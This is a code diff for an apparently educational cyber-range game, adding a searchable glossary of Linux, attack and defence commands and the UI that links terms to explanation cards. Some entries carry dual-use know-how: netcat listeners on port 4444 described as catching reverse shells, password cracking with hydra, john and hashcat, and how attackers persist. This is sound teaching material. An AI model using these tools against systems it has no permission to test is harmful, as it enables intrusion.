+    groups: c2('Lists the groups a user belongs to. Membership of the sudo group usually means "may become root".', { u: "groups [user]", e: ["groups"], see: ["group", "cmd:id"] }),
+    sudo: c2("Runs one command as root, the all-powerful user. sudo -l lists what you are allowed to run that way. Rules that are too generous are a classic way for attackers to take over a machine.", { see: ["root", "sudoers", "privilege-escalation"] }),
+    su: c2("Switches to another user. It asks for the password of that user, while sudo asks for your own.", { see: ["cmd:sudo", "root"] }),
+    passwd: c2("Changes a password. As root you can change anyone's, which is one way to lock an intruder out of a stolen account.", { see: ["etc-passwd", "cmd:usermod"] }),
+    usermod: c2("Changes an existing account. -L locks its password and -U unlocks it. A locked password does not stop someone who logs in with an SSH key.", { see: ["account", "ssh-key"] }),
+    useradd: c2("Creates a user account. An account nobody asked for is a warning sign, because attackers add them to get back in later.", { u: "useradd name", e: ["sudo useradd nora"], see: ["persistence", "account", "cmd:userdel"] }),
+    adduser: c2("A friendlier way to create an account.", { same: "useradd", u: "adduser name", e: ["sudo adduser nora"] }),
+    userdel: c2("Deletes a user account. With -r it removes their home folder too, so save any evidence first.", { see: ["cmd:useradd", "forensics"] }),
+    deluser: c2("Another name for deleting an account.", { same: "userdel", u: "deluser name", e: ["sudo deluser support"] }),
+    who: c2("Lists who is logged in at this moment and where they are connecting from.", { see: ["cmd:last", "cmd:w"] }),
+    w: c2("Like who, and also shows what each person is running.", { same: "who", u: "w", e: ["w"] }),
+    last: c2("Shows recent logins, newest first. A login from an address you do not recognise deserves a closer look.", { see: ["cmd:who", "log"] }),
+    /* system */
+    ps: c2(`Lists the programs that are running, who started them and their numbers. "ps aux" shows everyone's.`, { see: ["process", "pid", "cmd:kill"] }),
+    top: c2("Shows running programs, with the busiest first. On a real system the list keeps updating.", { u: "top", e: ["top"], see: ["cmd:ps", "process"] }),
+    kill: c2("Stops a program by its process number. Find the number with ps or ss first.", { see: ["pid", "cmd:ps", "cmd:pkill"] }),
+    pkill: c2("Stops programs by name instead of number. With -u it stops everything a user is running, which throws them off the machine.", { see: ["cmd:kill", "process"] }),
+    killall: c2("Stops every program with a given name.", { same: "pkill", u: "killall name", e: ["sudo killall nc"] }),
+    ss: c2('Shows network connections. "ss -tulpn" lists what is listening for visitors, and "ss -tnp" lists who is connected right now.', { see: ["port", "socket", "reverse-shell"] }),
+    netstat: c2("The older tool for the same job as ss.", { same: "ss", u: "netstat -tulpn", e: ["netstat -tulpn"] }),
+    systemctl: c2("Starts, stops and checks background services such as the web server. Most services read their settings only when they start, so restart them after a change.", { see: ["service", "config-file", "cmd:journalctl"] }),
+    service: c2("An older, shorter way to control services.", { same: "systemctl", u: "service NAME restart", e: ["sudo service ssh restart"] }),
+    journalctl: c2("Reads the system journal, where Linux services write down what they do. -u picks one service.", { see: ["log", "service"] }),
+    crontab: c2("Shows the jobs a user has scheduled to run on their own. Attackers hide here so that their program keeps coming back.", { see: ["cron", "persistence"] }),
+    df: c2("Shows how full each disk is.", { u: "df", e: ["df"], see: ["cmd:free"] }),
+    free: c2("Shows how much memory is in use and how much is left.", { u: "free", e: ["free"], see: ["cmd:df"] }),
+    uname: c2("Prints the operating system and kernel version. Attackers check it for known holes, and defenders check it for missing updates.", { u: "uname -a", e: ["uname -a"], see: ["kernel", "patch"] }),
+    hostname: c2("Prints the name of the machine you are on. Useful when you have several terminals open.", { u: "hostname", e: ["hostname"], see: ["host"] }),
+    date: c2("Prints the current date and time.", { u: "date", e: ["date"] }),
+    uptime: c2("Shows how long the machine has been running since its last restart.", { u: "uptime", e: ["uptime"] }),
+    env: c2("Lists environment variables, the named settings your shell hands to programs. Passwords are sometimes left in them.", { u: "env", e: ["env"], see: ["environment-variable"] }),
+    export: c2("Sets an environment variable for the programs you start from this shell.", { u: "export NAME=value", e: ["export TARGET=10.10.10.20"], see: ["environment-variable"] }),
+    /* shell words */
+    type: c2("Tells you what a command name refers to: a program on disk or something built into the shell.", { u: "type name", e: ["type cd"], see: ["cmd:which"] }),
+    which: c2("Shows where a program is stored on disk.", { u: "which name", e: ["which nmap"], see: ["cmd:type", "path-variable"] }),
+    for: c2("Repeats a command for each item in a list. It saves typing the same thing for ten machines.", { u: "for x in LIST; do COMMAND; done", e: ["for i in 20 30 40; do ping -c 1 10.10.10.$i; done"], see: ["script", "cmd:while"] }),
+    while: c2("Repeats commands for as long as a test is true.", { u: "while TEST; do COMMAND; done", see: ["cmd:for", "script"] }),
+    if: c2("Runs commands only when a test succeeds.", { u: "if TEST; then COMMAND; fi", see: ["script"] }),
+    function: c2("Gives a name to a group of commands so you can run them all with one word.", { u: "function name { COMMANDS; }", see: ["script"] }),
+    true: c2("Does nothing and reports success. Used in scripts.", { u: "true", see: ["script"] }),
+    false: c2("Does nothing and reports failure. As a login shell it is a way to stop an account from logging in.", { u: "false", see: ["script"] }),
+    bash: c2("The most common Linux shell, the program that reads what you type. Starting bash as root gives you a root shell.", { u: "bash [script]", e: ["bash scan.sh"], see: ["shell", "root", "script"] }),
+    sh: c2("The basic shell that every Unix-like system has.", { same: "bash", u: "sh [script]", e: ["sh scan.sh"] }),
+    dash: c2("A small, fast shell used for system scripts on Debian and Ubuntu.", { same: "bash", u: "dash [script]", e: ["dash scan.sh"] }),
+    /* network */
+    ip: c2('Shows how this machine is connected. "ip a" lists its addresses and "ip r" shows which way traffic leaves.', { see: ["ip-address", "network-interface", "routing-table"] }),
+    ifconfig: c2("The older tool for showing addresses.", { same: "ip", u: "ifconfig", e: ["ifconfig"] }),
+    ping: c2('Asks a machine "are you there?" and times the answer. No answer does not prove it is off, because many firewalls ignore ping.', { see: ["icmp", "latency", "cmd:nmap"] }),
+    dig: c2("Asks DNS which address belongs to a name. Add a record type such as MX to ask for something else.", { see: ["dns", "dns-record", "zone-transfer"] }),
+    nslookup: c2("A simpler tool that asks DNS for an address.", { same: "dig", u: "nslookup name", e: ["nslookup shop.tayri.lab"] }),
+    host: c2("The shortest way to look a name up in DNS.", { same: "dig", u: "host name", e: ["host shop.tayri.lab"] }),
+    whois: c2("Looks up who registered a domain name. It asks a public register, so the target never sees it.", { see: ["domain", "reconnaissance"] }),
+    curl: c2("Fetches a web page as raw text and lets you control every part of the request. -i also shows the headers, -d sends form data and -b sends a cookie.", { see: ["http", "http-header", "cookie"] }),
+    wget: c2("Downloads a file from the web and saves it to disk.", { u: "wget URL", e: ["wget http://shop.tayri.lab/robots.txt"], see: ["cmd:curl", "http"] }),
+    ssh: c2("Opens a secure terminal on another machine. Everything you type is encrypted on the way. It logs you in with a password or, better, a key.", { see: ["ssh-protocol", "ssh-key", "brute-force"] }),
+    scp: c2("Copies files to or from another machine through SSH, so the contents are encrypted on the way.", { see: ["cmd:ssh", "exfiltration"] }),
+    nc: c2("Netcat. Opens a plain connection to a port, or listens on one with -l. Useful for testing, and also how a simple reverse shell is caught.", { see: ["port", "reverse-shell", "banner"] }),
+    ncat: c2("A newer version of netcat, made by the nmap project.", { same: "nc", u: "ncat HOST PORT", e: ["ncat -lvnp 4444"] }),
+    netcat: c2("The full name of nc.", { same: "nc", u: "netcat HOST PORT", e: ["netcat -lvnp 4444"] }),
+    tcpdump: c2("Records the packets passing through this machine. With -A it prints their contents, which shows why sending passwords without encryption is dangerous.", { see: ["packet", "sniffing", "encryption"] }),
+    python3: c2("Runs Python programs. In this lab it is used for its one-line web server, a quick way to hand files to another machine.", { see: ["http", "script"] }),
+    python: c2("Another name for Python.", { same: "python3", u: "python -m http.server PORT", e: ["python -m http.server 8000"] }),
+    /* attack */
+    nmap: c2("Finds out which machines are on a network, which ports they have open and which software answers there. Use -sn to look for machines only and -sV to identify versions. Scan only what you have permission to scan.", { see: ["port-scan", "port", "ping-sweep", "scope"] }),
+    gobuster: c2("Guesses page and folder names on a website from a wordlist, to find pages nobody linked to. It is noisy: every wrong guess leaves a 404 in the log.", { see: ["wordlist", "http-status", "reconnaissance"] }),
+    hydra: c2("Tries many passwords against a login, over the network. It is loud, because every wrong guess is written to the log of the target.", { see: ["brute-force", "wordlist", "cmd:john"] }),
+    john: c2("John the Ripper. Works out passwords from stolen hashes by hashing each guess and comparing. It runs on your own machine, so the target sees nothing.", { see: ["hash", "cracking", "wordlist"] }),
+    hashcat: c2("Cracks hashes very fast, usually with a graphics card. You choose the hash type by number: -m 0 is MD5 and -m 1400 is SHA-256.", { see: ["hash", "cracking", "cmd:john"] }),
+    hashid: c2("Guesses which type of hash you have from its length and shape. Several types look alike, so treat the answer as a hint.", { see: ["hash", "cmd:hashcat"] }),
+    submit: c2("Hands in a flag. This command belongs to Breachpoint and does not exist on real systems.", { see: ["flag"] }),
+    newip: c2("Gives you a different lab address after a defender blocks you. It belongs to Breachpoint, and shows why blocking one address is rarely enough.", { see: ["ip-address", "firewall"] }),
+    /* defense */
+    ufw: c2("A simple firewall for Linux. Block everything incoming by default, then allow only the ports you need. Allow SSH before you enable it, or you can lock yourself out.", { see: ["firewall", "default-deny", "port"] }),
+    "fail2ban-client": c2("Controls fail2ban, a service that reads the logs and blocks an address after too many failed logins.", { see: ["fail2ban", "brute-force", "firewall"] }),
+    isolate: c2("Cuts a machine off from the network so an attacker or a virus cannot spread from it. The machine stays on, so you can still investigate. This command belongs to Breachpoint; real teams do the same from their security tools.", { see: ["containment", "incident-response"] }),
+    /* crypto */
+    base64: c2("Turns any data into plain letters and digits, and back again with -d. It is a way of writing data, not a way of protecting it: anyone can undo it.", { see: ["encoding", "encryption"] }),
+    md5sum: c2("Calculates the MD5 fingerprint of a file. MD5 is broken, because two different files can be made to share one fingerprint. Use sha256sum when it matters.", { see: ["hash", "md5", "cmd:sha256sum"] }),
+    sha1sum: c2("Calculates the SHA-1 fingerprint of a file. SHA-1 is also considered broken.", { u: "sha1sum file", e: ["sha1sum update.bin"], see: ["hash", "cmd:sha256sum"] }),
+    sha256sum: c2("Calculates the SHA-256 fingerprint of a file. If it matches the one the maker published, the file was not changed on the way to you.", { see: ["hash", "integrity"] }),
+    sha512sum: c2("The same idea as sha256sum with a longer fingerprint.", { same: "sha256sum", u: "sha512sum file", e: ["sha512sum update.bin"] }),
+    openssl: c2("A toolkit for encryption. It can lock files with a password, make keys and inspect the certificates that websites use.", { see: ["encryption", "tls", "certificate"] }),
+    /* help */
+    man: c2("Opens the manual for a command: what it does, its options and examples. Here you can also just click the command name.", { see: ["cmd:help"] }),
+    help: c2("Lists the commands on the machine you are on. Different machines have different tools.", { see: ["cmd:man"] }),
+    history: c2("Lists the commands you typed earlier. Investigators read it to see what an intruder did.", { see: ["forensics"] }),
+    clear: c2("Wipes the screen. Nothing is deleted; it only tidies the view."),
+    exit: c2("Closes the current shell. If you are logged in to another machine or have become root, it takes you one step back.", { see: ["shell", "cmd:ssh"] }),
+    logout: c2("Leaves a login session.", { same: "exit", u: "logout", e: ["logout"] }),
+    neofetch: c2("Prints a summary of the system next to its logo. Purely for show."),
+    fastfetch: c2("A faster take on neofetch.", { same: "neofetch", u: "fastfetch", e: ["fastfetch"] })
+  };
+  var COMMON_WORDS = new Set("find cut sort who last file type which for while if function help man history clear exit logout host hostname date top kill id head tail less more touch service free strings true false export env uptime isolate submit edit stat groups diff ip w ss su sh dash cat python bash ping echo".split(" "));
+  var opts = (name) => MAN[name]?.o || [];
+  var COMMAND_ENTRIES = Object.entries(CMD).map(([name, x]) => {
+    const base = x.same && CMD[x.same];
+    return {
+      id: "cmd:" + name,
+      title: name,
+      cat: "Commands",
+      command: true,
+      names: [name],
+      text: x.what,
+      usage: MAN[name]?.u || x.u,
+      examples: (MAN[name]?.e || x.e || []).slice(0, 3),
+      options: opts(name),
+      see: [...x.same ? ["cmd:" + x.same] : [], ...x.see || base?.see || []].filter((s2) => s2 !== "cmd:" + name)
+    };
+  });
+
+  // src/glossary/match.js
+  var ENTRIES = [...COMMAND_ENTRIES, ...TERMS].sort((a, b) => a.title.replace(/^\W+/, "").localeCompare(b.title.replace(/^\W+/, ""), "en", { sensitivity: "base" }));
+  var byId = new Map(ENTRIES.map((e) => [e.id, e]));
+  var exact = /* @__PURE__ */ new Map();
+  var loose = /* @__PURE__ */ new Map();
+  for (const e of ENTRIES) for (const n of e.names) (e.command || /[A-Z]/.test(n) ? exact : loose).set(n, e);
+  var lookup = (s2) => exact.get(s2) || loose.get(s2.toLowerCase());
+  var quote = (s2) => s2.replace(/[.*+?^${}()|[\]\\/]/g, "\\$&");
+  var names = [...new Set(ENTRIES.flatMap((e) => e.names))].sort((a, b) => b.length - a.length);
+  var FIND = new RegExp(`(?<![\\w./:@=$-])(?:${names.map(quote).join("|")})(?![\\w=@]|[:/.-]\\w|:\\/)`, "gi");
+  var AT_START = /(?:^|[|;&(]|\bsudo|\b[Tt]ry:|\bthen:|-exec)\s*$/;
+  var HAS_ARGS = /^\s+(?:-{1,2}\w|[/~'"|]|\.\.?(?:\s|$)|[\w./-]+\.(?:txt|log|md|conf|csv|sh|py|bak|bin|enc)\b)/;
+  var usedAsCommand = (text, i, end, code3) => code3 ? AT_START.test(text.slice(0, i)) : HAS_ARGS.test(text.slice(end));
+  function findTerms(text, { code: code3 = false, seen = /* @__PURE__ */ new Set() } = {}) {
+    const out = [];
+    FIND.lastIndex = 0;
+    for (let m2; m2 = FIND.exec(text); ) {
+      const start = m2.index, end = start + m2[0].length;
+      let e = lookup(m2[0]);
+      if (e?.command && COMMON_WORDS.has(m2[0]) && !usedAsCommand(text, start, end, code3)) e = loose.get(m2[0].toLowerCase());
+      if (!e || seen.has(e.id)) continue;
+      seen.add(e.id);
+      out.push({ start, end, entry: e });
+    }
+    return out;
+  }
+  var define = (s2) => {
+    const q = s2.trim();
+    return lookup(q) || lookup(q.toLowerCase()) || lookup(q.toUpperCase()) || null;
+  };
+  function search(q, cat = "") {
+    const s2 = q.trim().toLowerCase();
+    const pool = cat ? ENTRIES.filter((e) => e.cat === cat) : ENTRIES;
+    if (!s2) return pool;
+    const score = (e) => {
+      const n = [e.title, ...e.names].map((x) => x.toLowerCase());
+      if (n.includes(s2)) return 0;
+      if (n.some((x) => x.startsWith(s2))) return 1;
+      if (n.some((x) => x.includes(s2))) return 2;
+      return s2.length > 2 && `${e.text} ${e.why || ""}`.toLowerCase().includes(s2) ? 3 : 9;
+    };
+    return pool.map((e) => [score(e), e]).filter(([n]) => n < 9).sort((a, b) => a[0] - b[0]).map(([, e]) => e);
+  }
+
+  // src/ui/glossary.js
+  function linkTerms(root) {
+    const seen = new Set([...root.querySelectorAll("[data-gl]")].map((x) => x.dataset.gl));
+    const walk = document.createTreeWalker(root, NodeFilter.SHOW_TEXT, { acceptNode: (n) => n.parentElement.closest("button,a,input,textarea,[data-gl]") ? NodeFilter.FILTER_REJECT : NodeFilter.FILTER_ACCEPT });
+    const nodes = [];
+    while (walk.nextNode()) nodes.push(walk.currentNode);
+    for (const n of nodes) {
+      const text = n.data, hits = findTerms(text, { code: !!n.parentElement.closest("code,strong"), seen });
+      if (!hits.length) continue;
+      const parts = [];
+      let at = 0;
+      for (const { start, end, entry } of hits) {
+        parts.push(text.slice(at, start), h("span", { class: "gl", "data-gl": entry.id, role: "button", tabindex: "0", "aria-haspopup": "dialog" }, text.slice(start, end)));
+        at = end;
+      }
+      n.replaceWith(...parts, text.slice(at));
+    }
+    return root;
+  }
+  function body(e, go, { full = false } = {}) {
+    const see = e.see.map((id) => byId.get(id)).filter(Boolean);
+    return [
+      h("p", { class: "gl-text" }, e.text),
+      e.why && h("p", { class: "gl-why" }, h("b", {}, "Why it matters "), e.why),
+      e.usage && h("div", { class: "gl-sec" }, h("h5", {}, "How to type it"), h("code", {}, e.usage)),
+      e.examples?.length ? h("div", { class: "gl-sec" }, h("h5", {}, full && e.examples.length > 1 ? "Examples" : "Example"), ...e.examples.slice(0, full ? 3 : 1).map((x) => h("code", {}, x))) : null,
+      full && e.options?.length ? h("div", { class: "gl-sec" }, h("h5", {}, "Options"), h("pre", {}, e.options.join("\n"))) : null,
+      see.length ? h("div", { class: "gl-see" }, h("h5", {}, "Related"), ...see.map((s2) => h("button", { onclick: () => go(s2.id) }, s2.title))) : null
+    ].filter(Boolean);
+  }
+  var heading = (e) => h("div", { class: "gl-h" }, h("h4", { class: e.command ? "mono" : "" }, e.title), h("span", { class: "gl-cat" }, e.command ? "Command" : e.cat));
+  var card = null;
+  var onOpen = () => {
+  };
+  function closeCard() {
+    if (!card) return;
+    const { node, back } = card;
+    card = null;
+    node.remove();
+    if (back?.isConnected) back.focus({ preventScroll: true });
+  }
+  function showCard(id, rect, back) {
+    if (card) card.node.remove();
+    const node = h("div", { class: "gl-card", role: "dialog", "aria-label": "Explanation" });
+    const fill2 = (e) => {
+      node.replaceChildren(
+        h("div", { class: "gl-top" }, heading(e), h("button", { class: "gl-x", "aria-label": "Close", html: ICON.x, onclick: closeCard })),
+        h("div", { class: "gl-body" }, ...body(e, (to) => fill2(byId.get(to)))),
+        h("div", { class: "gl-foot" }, h("button", { onclick: () => {
+          card = null;
+          node.remove();
+          onOpen(e.id);
+        } }, "Open in glossary"), h("kbd", {}, "Esc"))
+      );
+      place();
+    };
+    const place = () => {
+      const w = node.offsetWidth, ht = node.offsetHeight, gap = 8, W2 = innerWidth, H2 = innerHeight;
+      const below = rect.bottom + gap + ht <= H2 - gap, above = rect.top - gap - ht >= gap;
+      node.style.left = Math.max(gap, Math.min(rect.left, W2 - w - gap)) + "px";
+      node.style.top = (below ? rect.bottom + gap : above ? rect.top - gap - ht : Math.max(gap, H2 - ht - gap)) + "px";
+    };
+    document.body.append(node);
+    card = { node, back };
+    fill2(byId.get(id));
+  }
+  function wordAt(line, x, y) {
+    const walk = document.createTreeWalker(line, NodeFilter.SHOW_TEXT), r = document.createRange();
+    while (walk.nextNode()) {
+      const n = walk.currentNode;
+      r.selectNodeContents(n);
+      if (![...r.getClientRects()].some((b) => x >= b.left && x <= b.right && y >= b.top && y <= b.bottom)) continue;
+      for (const m2 of n.data.matchAll(/[\w/][\w./-]*/g)) {
+        r.setStart(n, m2.index);
+        r.setEnd(n, m2.index + m2[0].length);
+        const b = [...r.getClientRects()].find((q) => x >= q.left && x <= q.right && y >= q.top && y <= q.bottom);
+        if (b) return { word: m2[0].replace(/[.:-]+$/, ""), rect: b };
+      }
+    }
+    return null;
+  }
+  function initGlossary({ open }) {
+    onOpen = open;
+    let back = null;
+    document.addEventListener("mousedown", (e) => {
+      if (card && !card.node.contains(e.target)) {
+        card.back = null;
+        closeCard();
+      }
+      const g = e.target.closest?.(".gl");
+      if (!g) return;
+      back = document.activeElement;
+      if (!g.closest("code")) {
+        e.preventDefault();
+        e.stopPropagation();
+      }
+    }, true);
+    document.addEventListener("click", (e) => {
+      const g = e.target.closest?.(".gl");
+      if (g) {
+        if (getSelection().toString()) return;
+        showCard(g.dataset.gl, g.getClientRects()[0], back);
+        if (back !== document.body) back?.focus?.({ preventScroll: true });
+        return;
+      }
+      const line = e.ctrlKey && e.target.closest?.(".term-line");
+      if (!line) return;
+      const hit = wordAt(line, e.clientX, e.clientY), entry = hit && define(hit.word);
+      if (entry) showCard(entry.id, hit.rect, document.activeElement);
+    });
+    document.addEventListener("keydown", (e) => {
+      if (e.key === "F1") {
+        e.preventDefault();
+        closeCard();
+        open();
+        return;
+      }
+      if (card && e.key === "Escape") {
+        e.preventDefault();
+        e.stopPropagation();
+        closeCard();
+        return;
+      }
+      const g = (e.key === "Enter" || e.key === " ") && e.target.closest?.(".gl");
+      if (g) {
+        e.preventDefault();
+        showCard(g.dataset.gl, g.getClientRects()[0], g);
+        card.node.querySelector(".gl-x").focus();
+      }
+    }, true);
+    document.addEventListener("scroll", (e) => {
+      if (card && !card.node.contains(e.target) && !e.target.closest?.(".term")) closeCard();
+    }, true);
+    addEventListener("resize", closeCard);
+  }
+  function GlossaryApp(startId) {
+    let cat = "", cur = null;
+    const trail = [];
+    const input = h("input", { placeholder: `Search ${ENTRIES.length} terms and commands`, spellcheck: "false", "aria-label": "Search the glossary" });
+    const chips = h("div", { class: "gl-chips" }), list2 = h("div", { class: "gl-list" }), detail = h("div", { class: "gl-detail" });
+    const node = h("div", { class: "glossary" }, h("div", { class: "gl-side" }, h("div", { class: "gl-q" }, input), chips, list2), detail);
+    const mark2 = () => list2.querySelectorAll("button").forEach((b) => b.classList.toggle("sel", b.dataset.id === cur));
+    const show = (id, { keep: keep2 = true } = {}) => {
+      const e = byId.get(id);
+      if (!e) return;
+      if (keep2 && cur && cur !== id) trail.push(cur);
+      cur = id;
+      node.classList.add("reading");
+      mark2();
+      const backBtn = h("button", { class: "gl-back", onclick: () => {
+        const p = trail.pop();
+        if (p) show(p, { keep: false });
+        else {
+          node.classList.remove("reading");
+          input.focus();
+        }
+      } }, h("span", { class: "ic", html: ICON.back }), trail.length ? byId.get(trail.at(-1)).title : "All terms");
+      if (!trail.length) backBtn.classList.add("root");
+      detail.replaceChildren(backBtn, heading(e), ...body(e, show, { full: true }));
+      detail.scrollTop = 0;
+    };
+    const render = () => {
+      const hits = search(input.value, cat);
+      list2.replaceChildren(...hits.map((e) => h("button", { "data-id": e.id, onclick: () => {
+        trail.length = 0;
+        show(e.id, { keep: false });
+      } }, h("span", { class: e.command ? "nm mono" : "nm" }, e.title), h("span", { class: "gl-cat" }, e.command ? "Command" : e.cat))));
+      if (!hits.length) list2.append(h("div", { class: "gl-none" }, `Nothing matches "${input.value.trim()}"${cat ? ` in ${cat}` : ""}.`, cat && search(input.value).length ? h("button", { class: "gl-all", onclick: () => {
+        cat = "";
+        drawChips();
+        render();
+        input.focus();
+      } }, "Search all categories") : null));
+      list2.scrollTop = 0;
+      mark2();
+    };
+    const chip = (label, v) => h("button", { class: v === cat ? "on" : "", "aria-pressed": String(v === cat), onclick: () => {
+      cat = v;
+      drawChips();
+      render();
+    } }, label);
+    const drawChips = () => chips.replaceChildren(chip("All", ""), ...CATEGORIES.map((c3) => chip(c3, c3)));
+    input.addEventListener("input", () => {
+      node.classList.remove("reading");
+      render();
+    });
+    input.addEventListener("keydown", (e) => {
+      if (e.key === "Enter") list2.querySelector("button")?.click();
+      else if (e.key === "ArrowDown") {
+        e.preventDefault();
+        list2.querySelector("button")?.focus();
+      }
+    });
+    list2.addEventListener("keydown", (e) => {
+      const d = { ArrowDown: "nextElementSibling", ArrowUp: "previousElementSibling" }[e.key];
+      if (!d) return;
+      e.preventDefault();
+      (document.activeElement[d] || (d[0] === "p" ? input : null))?.focus();
+    });
+    drawChips();
+    render();
+    detail.append(h("div", { class: "gl-none" }, "Pick a word to see what it means."));
+    if (startId) show(startId, { keep: false });
+    return { icon: ICON.glossary, title: "Glossary", sub: `${ENTRIES.length} entries`, node, glossary: true, show, focus: () => {
+      if (!node.contains(document.activeElement)) input.focus();
+    } };
+  }
+
   // src/ui/apps.js
   function TermApp(session2, entry, wm2) {
-    const t = new Terminal(session2, entry, { onEdit: (ctx) => wm2.open(EditorApp(session2, ctx, wm2)) });
-    session2.terms.push(t);
-    return { icon: ICON.term, title: "Terminal", sub: `${entry.user}@${entry.host}`, node: t.root, focus: () => t.focus(), term: t, dispose: () => {
-      const i = session2.terms.indexOf(t);
+    const t2 = new Terminal(session2, entry, { onEdit: (ctx) => wm2.open(EditorApp(session2, ctx, wm2)) });
+    session2.terms.push(t2);
+    return { icon: ICON.term, title: "Terminal", sub: `${entry.user}@${entry.host}`, node: t2.root, focus: () => t2.focus(), term: t2, dispose: () => {
+      const i = session2.terms.indexOf(t2);
       if (i >= 0) session2.terms.splice(i, 1);
     } };
   }
@@ -4760,6 +5370,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         stepsEl.append(row);
         return { row, box };
       });
+      if (level !== "expert") [head.firstChild, ...stepsEl.querySelectorAll(".do, .hint")].forEach((b) => linkTerms(b));
       stepsEl.append(h("li", { class: "later tiny muted" }));
     };
     const picker = DifficultyPicker({ compact: true, get: () => session2.level, set: (id) => {
@@ -4851,10 +5462,10 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       "div",
       { class: "logv" },
       h("div", { class: "q" }, input, h("button", { onclick: go }, "Search")),
-      h("div", { class: "chips" }, ...chips.map((c2) => h("button", { onclick: () => {
-        input.value = c2;
+      h("div", { class: "chips" }, ...chips.map((c3) => h("button", { onclick: () => {
+        input.value = c3;
         go();
-      } }, c2))),
+      } }, c3))),
       summary,
       result
     );
@@ -4867,8 +5478,8 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     return { icon: ICON.log, title: "Log Search", sub: "SOC", node, focus: () => input.focus(), dispose: () => off() };
   }
   function logLine(e, hit) {
-    const t = new Date(e.t);
-    const hh = `${String(t.getHours()).padStart(2, "0")}:${String(t.getMinutes()).padStart(2, "0")}:${String(t.getSeconds()).padStart(2, "0")}`;
+    const t2 = new Date(e.t);
+    const hh = `${String(t2.getHours()).padStart(2, "0")}:${String(t2.getMinutes()).padStart(2, "0")}:${String(t2.getSeconds()).padStart(2, "0")}`;
     return h("div", { class: "le" + (hit ? " hit" : ""), html: `<span class="t">${hh}</span><span class="s">${esc2(e.source)}</span><span>${esc2(e.host)} ${esc2(e.msg)}</span>` });
   }
   function AlertApp(session2, wm2) {
@@ -4879,7 +5490,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     list2.append(empty);
     const add2 = (a) => {
       empty.remove();
-      list2.prepend(h("div", { class: "alert " + a.sev }, h("div", { class: "top" }, h("span", { class: "pill " + a.sev }, a.sev.toUpperCase()), h("span", { class: "nm" }, a.rule), a.ip && h("span", { class: "ip" }, a.ip)), h("div", { class: "tip" }, a.tip || "")));
+      list2.prepend(h("div", { class: "alert " + a.sev }, h("div", { class: "top" }, h("span", { class: "pill " + a.sev }, a.sev.toUpperCase()), h("span", { class: "nm" }, a.rule), a.ip && h("span", { class: "ip" }, a.ip)), linkTerms(h("div", { class: "tip" }, a.tip || ""))));
     };
     w.alerts.forEach(add2);
     const off = w.on((e) => {
@@ -4951,9 +5562,9 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       node.innerHTML = "";
       const got = session2.flagsFound;
       node.append(h("div", { class: "pad tiny muted" }, `${got.size} of ${session2.targets.length} flags found. Use  submit FLAG{...}  in the terminal.`));
-      session2.targets.forEach((t) => {
-        const has2 = got.has(t.flag);
-        node.append(h("div", { class: "row score " + (has2 ? "got" : ""), style: {} }, ICON_span(ICON.flag), h("div", {}, h("div", { class: "fl" }, t.name), has2 ? h("div", { class: "tiny", style: { color: "var(--green)", fontFamily: "var(--mono)" } }, t.flag) : null), h("span", { class: "st" }, has2 ? "captured" : "hidden")));
+      session2.targets.forEach((t2) => {
+        const has2 = got.has(t2.flag);
+        node.append(h("div", { class: "row score " + (has2 ? "got" : ""), style: {} }, ICON_span(ICON.flag), h("div", {}, linkTerms(h("div", { class: "fl" }, t2.name)), has2 ? h("div", { class: "tiny", style: { color: "var(--green)", fontFamily: "var(--mono)" } }, t2.flag) : null), h("span", { class: "st" }, has2 ? "captured" : "hidden")));
       });
     };
     const off = session2.w.on((e) => {
@@ -4978,13 +5589,18 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
   <tr><td>Alt+Tab</td><td>Cycle focus between windows</td></tr>
   <tr><td>Tab (in terminal)</td><td>Auto-complete commands and paths</td></tr>
   <tr><td>Ctrl+C</td><td>Stop a running command</td></tr>
+  <tr><td>F1</td><td>Open the glossary</td></tr>
+  <tr><td>Ctrl+click (in terminal)</td><td>Explain the word you click</td></tr>
   </table>
   <h3>Colors</h3>
   <p>Click <strong>Theme</strong> at the right end of the top bar to change the colors of the whole app. Your choice is remembered.</p>
+  <h3>Words you do not know</h3>
+  <p>Click any word with a <span class="gl-sample">dotted line</span> under it for a plain explanation. The <strong>Glossary</strong> has every term and command in one place, with a search box.</p>
   <h3>In the terminal</h3>
   <p>Type <code>help</code> to list every command on the machine, and <code>man nmap</code> (or any command) for how to use it with examples. Start with the <strong>Foundations</strong> missions if the terminal is new to you.</p>
   <h3>Flags</h3>
   <p>Challenges hide a <code>FLAG{...}</code>. When you find one, hand it in with <code>submit FLAG{...}</code>.</p>`;
+    node.querySelectorAll("p").forEach((p) => linkTerms(p));
     return { icon: ICON.help, title: "Help", sub: "getting started", node };
   }
 
@@ -4997,7 +5613,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     { id: "daylight", name: "Daylight", about: "Light background for bright rooms.", sys: "Daylight" }
   ];
   var KEY = "bp-theme";
-  var known = (id) => THEMES.some((t) => t.id === id);
+  var known = (id) => THEMES.some((t2) => t2.id === id);
   var listeners = /* @__PURE__ */ new Set();
   var current = THEMES[0].id;
   try {
@@ -5007,7 +5623,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
   }
   var apply = () => {
     document.documentElement.dataset.theme = current;
-    DESKTOP.theme = THEMES.find((t) => t.id === current).sys;
+    DESKTOP.theme = THEMES.find((t2) => t2.id === current).sys;
     listeners.forEach((f2) => f2(current));
   };
   apply();
@@ -5068,14 +5684,14 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       for (let x = -10; x < 1600; x += step * (0.55 + r() * 0.8)) {
         const y = ground + Math.sin(x / 210 + k * 2) * roll, H2 = size * (0.55 + r() * 0.75), W2 = H2 * 0.2, tiers = 6;
         d += `L${n1(x - W2)} ${n1(y)}`;
-        for (let t = 0; t < tiers; t++) {
-          const f2 = 1 - t / tiers, g = 1 - (t + 1) / tiers;
-          d += `L${n1(x - W2 * f2)} ${n1(y - H2 * t / tiers)}L${n1(x - W2 * g * 0.62)} ${n1(y - H2 * (t + 0.85) / tiers)}`;
+        for (let t2 = 0; t2 < tiers; t2++) {
+          const f2 = 1 - t2 / tiers, g = 1 - (t2 + 1) / tiers;
